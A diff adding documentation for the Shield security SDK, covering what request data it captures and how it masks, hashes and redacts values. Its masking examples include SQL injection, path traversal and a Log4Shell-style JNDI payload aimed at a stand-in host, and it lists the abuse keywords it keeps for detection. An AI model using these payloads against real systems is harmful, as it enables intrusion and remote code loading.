@@ -1,0 +1,120 @@
+---
+title: "What gets sent"
+description: "What the Shield SDK captures, how it masks, hashes, and redacts values, and how to change it."
+---
+
+import EarlyAccess from "/snippets/shield-early-access.mdx";
+
+<EarlyAccess />
+
+For each request, the SDK sends one event to Shield. Values are masked to their shape before they leave your server.
+
+## Captured fields
+
+| Field | Sent as |
+|---|---|
+| Time | When the request arrived. |
+| Client IP | Raw. IPv6 addresses are cut to their `/64`. See [Client IP](#client-ip). |
+| Method | Raw. |
+| Path | Raw, without the query string. |
+| Query values | Masked. Parameter names are raw. |
+| Safe headers | Raw. See the list below. |
+| `Authorization` | The scheme raw, the rest hashed: `Bearer h:9c41e0d2…`. |
+| Cookies | Every cookie by name, each value hashed. |
+| Other headers | Masked. |
+| Body | The first 8 KB, masked. JSON, form, GraphQL, and `text/*` only. |
+| Response | Status, size, and latency. |
+| User | What your [`actor` hook](/shield/identify-users) returns, as is. |
+
+Safe headers are sent raw: `host`, `user-agent`, `accept`, `accept-language`, `accept-encoding`, `content-type`, `content-length`, `origin`, `referer`, `cache-control`, `connection`, `pragma`, `dnt`, `te`, `upgrade-insecure-requests`, `priority`, `x-requested-with`, and every `sec-fetch-*` and `sec-ch-ua*` header.
+
+## Masking
+
+Masking keeps the shape of a value and drops its content:
+
+- Lower-case and other letters become `a`. Upper-case letters become `A`.
+- Digits become `9`.
+- Punctuation and spaces stay.
+- Strings used in abuse stay as they are: SQL keywords such as `select`, `union`, `or`, and `sleep`; `script`, `onerror`, `alert`, `document.cookie`, `javascript:`; `jndi`, `ldap`; `etc/passwd`, `../`, `..\`; `${`, `{{`, and `__schema`.
+- Each masked value starts with a short keyed hash of the original, so Shield can tell whether two values are the same without reading them.
+
+| On your server | Sent to Shield |
+|---|---|
+| `jo@example.com` | `h:0d7c11ab\|aa@aaaaaaa.aaa` |
+| `' OR 1=1--` | `h:3f9a0c12\|' OR 9=9--` |
+| `../../etc/passwd` | `h:7e21b0f4\|../../etc/passwd` |
+| `${jndi:ldap://evil.example/a}` | `h:c85d2a19\|${jndi:ldap://aaaa.aaaaaaa/a}` |
+
+Values are cut to 1,024 characters before masking.
+
+## Hashing
+
+Cookies and the `Authorization` header are hashed with HMAC-SHA256 and a key unique to your workspace. Shield can match a ban on a session cookie or token without ever seeing it.
+
+## Redaction
+
+A query parameter, form field, or JSON key whose name contains `password`, `passwd`, `secret`, `token`, `otp`, `card`, `cvv`, `cvc`, `iban`, or `ssn` is sent as `[redacted:<length>]`. Redaction applies in every mode, including `full`.
+
+## Change what is captured
+
+<CodeGroup>
+```ts Node
+createShield({
+  key: process.env.SHIELD_KEY!,
+  capture: {
+    headers: {
+      allow: ["x-client-version"], // send raw
+      drop: ["x-internal-trace"],  // never send
+    },
+    query: "masked",               // "masked" | "full" | "drop"
+    body: "masked",                // "masked" | "full" | "off"
+    bodyRules: {
+      "/api/upload*": "off",
+      "/api/search": "full",
+    },
+  },
+});
+```
+
+```python Python
+Shield(
+    os.environ["SHIELD_KEY"],
+    capture={
+        "headers": {"allow": ["x-client-version"], "drop": ["x-internal-trace"]},
+        "query": "masked",
+        "body": "masked",
+        "body_rules": {"/api/upload*": "off", "/api/search": "full"},
+    },
+)
+```
+</CodeGroup>
+
+| Option | Default | Values |
+|---|---|---|
+| `headers.allow` | none | Headers to send raw, on top of the safe list. |
+| `headers.drop` | none | Headers never sent. |
+| `query` | `masked` | `masked`, `full` (raw values), or `drop` (no query values). |
+| `body` | `masked` | `masked`, `full` (raw values), or `off`. |
+| `bodyRules` | none | Path pattern to body mode. The first match wins. `*` matches any characters. |
+
+The SDK reads the body without consuming it, so your app still gets the full body.
+
+## Client IP
+
+The `proxy` option says where the client IP comes from.
+
+| `proxy` | IP from |
+|---|---|
+| `"auto"` (default) | Detected from the platform. See below. |
+| `"cloudflare"` | `cf-connecting-ip` |
+| `"vercel"` | `x-vercel-forwarded-for`, first entry |
+| `"aws-alb"` | `x-forwarded-for`, first entry |
+| `"fly"` | `fly-client-ip`, then `x-forwarded-for` |
+| `"none"` | The socket address |
+| `["x-real-ip", ...]` | These headers, in order |
+
+`"auto"` picks Vercel when `VERCEL` is set, Fly.io when `FLY_APP_NAME` is set, Cloudflare on Workers or when `cf-ray` is present, and AWS on ECS or Lambda. Otherwise it uses the socket address.
+
+<Warning>
+  Behind a proxy that `"auto"` does not detect, every request shows the proxy's IP. Set `proxy` to the header your proxy writes. Only name a header your proxy sets, since clients can send any header.
+</Warning>
